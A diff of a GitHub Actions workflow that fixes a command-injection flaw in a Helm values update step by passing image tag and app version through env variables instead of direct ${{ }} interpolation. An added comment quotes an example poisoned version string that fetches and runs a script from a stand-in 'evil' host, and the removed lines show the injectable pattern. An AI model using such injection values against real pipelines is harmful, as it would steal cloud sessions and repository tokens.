@@ -94,9 +94,20 @@ jobs:
         # H4 audit Issue 6: Chart.yaml appVersion must track the deployed
         # image tag so `helm history` / `helm list` show the same version
         # operators see in the running pod.
+        #
+        # bug_006 (/ultrareview): route image_tag / app_version through a
+        # step-level env: block instead of interpolating ${{ }} directly
+        # into the sed expression. Direct interpolation rendered any $()
+        # or backticks inside VERSION as shell command substitutions BEFORE
+        # sed ran — a poisoned VERSION (e.g. `1.0.0$(curl evil|sh)`) would
+        # exfiltrate the AWS OIDC session + GITHUB_TOKEN. env-var refs are
+        # expanded by bash without re-evaluating embedded $().
+        env:
+          TAG: ${{ needs.build-and-push.outputs.image_tag }}
+          APP_VER: ${{ needs.build-and-push.outputs.app_version }}
         run: |
-          sed -i "s|^  tag: .*|  tag: ${{ needs.build-and-push.outputs.image_tag }}|" "${{ env.HELM_VALUES_PATH }}"
-          sed -i "s|^appVersion:.*|appVersion: \"${{ needs.build-and-push.outputs.app_version }}\"|" "${{ env.CHART_PATH }}"
+          sed -i "s|^  tag: .*|  tag: ${TAG}|" "${{ env.HELM_VALUES_PATH }}"
+          sed -i "s|^appVersion:.*|appVersion: \"${APP_VER}\"|" "${{ env.CHART_PATH }}"
 
       - name: Commit and push updated Helm values
         run: |
